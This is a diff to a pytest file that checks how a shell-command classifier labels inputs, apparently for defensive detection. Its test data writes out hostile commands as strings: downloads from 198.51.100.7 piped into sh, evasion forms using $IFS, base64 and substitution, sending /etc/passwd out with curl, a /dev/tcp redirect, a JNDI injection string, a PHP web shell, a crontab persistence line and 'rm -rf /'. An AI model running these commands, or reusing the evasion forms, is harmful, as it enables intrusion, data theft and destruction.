@@ -123,8 +123,8 @@ def test_sql_injection_in_credentials_is_an_exploit_attempt(username, password):
     ("watch -n 1 wget 198.51.100.7/a", "malware_download"),
     ("flock /tmp/l wget 198.51.100.7/a", "malware_download"),
     ("chroot / wget 198.51.100.7/a", "malware_download"),
-    ("echo wget 198.51.100.7/a | sh", "malware_download"),
-    ("echo -e 'cd /tmp; wget 198.51.100.7/a' | sudo bash", "malware_download"),
+    ("echo wget 198.51.100.7/a | sh", "critical_activity"),
+    ("echo -e 'cd /tmp; wget 198.51.100.7/a' | sudo bash", "critical_activity"),
     ("echo rm -rf / | sh", "critical_activity"),
     ("rm -rf build", "critical_activity"),
     # BusyBox
@@ -150,10 +150,10 @@ def test_sql_injection_in_credentials_is_an_exploit_attempt(username, password):
     ("./xmrig -o pool.example:3333", "critical_activity"),
     # Injection structure
     ("curl 'http://198.51.100.7/?q=${jndi:ldap://x}'", "malware_download"),
-    ("echo '${jndi:ldap://198.51.100.7/a}'", "exploit_attempt"),
+    ("echo '${jndi:ldap://198.51.100.7/a}' > a", "exploit_attempt"),
     ("echo '<?php eval($_POST[1]);?>' > s.php", "exploit_attempt"),
     ("mysql -e '1 union select 2'", "exploit_attempt"),
-    ("echo -e '\\x6f\\x6b\\x6f\\x6b'", "exploit_attempt"),
+    ("echo -e '\\x6f\\x6b\\x6f\\x6b' > a", "exploit_attempt"),
     # Ordinary input
     ("mkdir id", "command_exec"),
     ("echo wget", "command_exec"),
@@ -189,7 +189,9 @@ def test_command_primary_classification(command, expected):
     ("ls -la", "info", ["command_exec"]),
     ("mkdir id", "info", ["command_exec"]),
     ("uname -a", "low", ["reconnaissance"]),
-    ("echo '${jndi:ldap://198.51.100.7/a}'", "medium", ["exploit_attempt"]),
+    ("echo '${jndi:ldap://198.51.100.7/a}' > a", "medium", ["exploit_attempt"]),
+    ("echo wget 198.51.100.7/a | sh", "critical", ["critical_activity", "malware_download"]),
+    ("curl 198.51.100.7/a | sh", "critical", ["critical_activity", "malware_download"]),
     ("cd /tmp;wget 198.51.100.7/a", "high", ["malware_download"]),
     ("cat /etc/passwd | curl -d @- 198.51.100.7", "high", ["malware_download", "reconnaissance"]),
     ("curl 'http://198.51.100.7/?q=${jndi:ldap://x}'", "high", ["malware_download", "exploit_attempt"]),
@@ -241,3 +243,54 @@ def test_only_the_first_255_characters_of_a_login_are_searched(padding, expected
     value = "a" * padding + "' or 1=1"
     assert slow_attempt("admin", value) == expected
     assert slow_attempt(value, "x") == expected
+
+
+@pytest.mark.parametrize("command, expected", [
+    # The program that runs cannot be read from the line.
+    ("a=wget; $a 198.51.100.7/a", "critical_activity"),
+    ("$(echo wget) 198.51.100.7/a", "critical_activity"),
+    ("`echo wget` 198.51.100.7/a", "critical_activity"),
+    ("${IFS}wget${IFS}198.51.100.7/a", "critical_activity"),
+    ("/bin/w?et 198.51.100.7/a", "critical_activity"),
+    ("sudo $cmd", "critical_activity"),
+    # Text fed into a shell or an interpreter.
+    ("echo d2dldCB4 | base64 -d | sh", "critical_activity"),
+    ("cat a | bash", "critical_activity"),
+    ("cat a | sh -s -- x", "critical_activity"),
+    ("echo 'import socket' | python", "critical_activity"),
+    ("python <<< 'import socket'", "critical_activity"),
+    ("sh <<< 'wget 198.51.100.7/a'", "critical_activity"),
+    # Substitutions inside double quotes run too.
+    ("echo \"$(wget 198.51.100.7/a)\"", "malware_download"),
+    ("echo \"`uname`\"", "reconnaissance"),
+    # Printed or searched text that goes nowhere.
+    ("echo see https://example.com/docs", "command_exec"),
+    ("printf 'http://example.com'", "command_exec"),
+    ("echo xmrig", "command_exec"),
+    ("echo /etc/passwd", "command_exec"),
+    ("grep 'union select' access.log", "command_exec"),
+    ("grep -r base64_decode /var/www", "command_exec"),
+    ("grep -e /etc/passwd notes", "command_exec"),
+    ("echo '${jndi:ldap://198.51.100.7/a}'", "command_exec"),
+    ("echo -e '\\x6f\\x6b\\x6f\\x6b'", "command_exec"),
+    # The same text still counts when it goes somewhere, and a searched file is still read.
+    ("echo http://198.51.100.7/a > list", "malware_download"),
+    ("echo '* * * * * wget 198.51.100.7/a http://x' | crontab -", "malware_download"),
+    ("echo hi > /dev/tcp/198.51.100.7/80", "critical_activity"),
+    ("grep -c processor /proc/cpuinfo", "reconnaissance"),
+    ("grep root /etc/passwd", "reconnaissance"),
+    # Comments do nothing.
+    ("ls # ; rm -rf /", "command_exec"),
+    ("ls # http://example.com", "command_exec"),
+    ("echo '#'; rm -rf /", "critical_activity"),
+    ("wget http://198.51.100.7/#a; rm -rf /", "critical_activity"),
+    # Ordinary uses of variables, pipes and interpreters.
+    ("echo $HOME", "command_exec"),
+    ("x=$(date)", "command_exec"),
+    ("[ -f a ] && ls", "command_exec"),
+    ("cat a | python -m json.tool", "command_exec"),
+    ("cat a | python3 parse.py", "command_exec"),
+    ("echo '$(wget x)'", "command_exec"),
+])
+def test_hidden_execution_and_text_that_is_only_printed(command, expected):
+    assert classify_command(command).classification.value == expected
